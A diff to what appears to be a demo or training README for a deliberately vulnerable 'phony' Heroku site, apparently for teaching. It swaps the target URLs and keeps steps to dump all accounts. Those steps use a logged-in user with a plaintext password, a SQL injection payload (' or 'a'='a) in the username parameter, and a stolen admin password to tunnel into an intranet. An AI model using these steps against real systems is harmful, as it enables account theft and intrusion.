@@ -8,12 +8,12 @@ SELECT * FROM products WHERE name LIKE "blah";
 ```
 
 ### Steps to get all usernames and passwords
-* http://phonypictures.herokuapp.com/
-* login: http://phonypictures.herokuapp.com/login `hero` `8arH0SrVhZV7pApyRl` 
-* accounts: http://phonypictures.herokuapp.com/account
-* search for `hero` and you get your own details: http://phonypictures.herokuapp.com/account?username=hero
-* search for `bigboss` and you get an error: http://phonypictures.herokuapp.com/account?username=bigboss
-* search for `' or 'a'='a` and you get everything!: http://phonypictures.herokuapp.com/account?username=%27+or+%27a%27%3D%27a
+* https://phony-amazone.herokuapp.com/
+* login: https://phony-amazone.herokuapp.com/login `hero` `8arH0SrVhZV7pApyRl` 
+* accounts: https://phony-amazone.herokuapp.com/account
+* search for `hero` and you get your own details: https://phony-amazone.herokuapp.com/account?username=hero
+* search for `bigboss` and you get an error: https://phony-amazone.herokuapp.com/account?username=bigboss
+* search for `' or 'a'='a` and you get everything!: https://phony-amazone.herokuapp.com/account?username=%27+or+%27a%27%3D%27a
 
 ## SSH Tunnel into the private intranet
 Use the IT guy's password to do an SSL tunnel into the company intranet. 
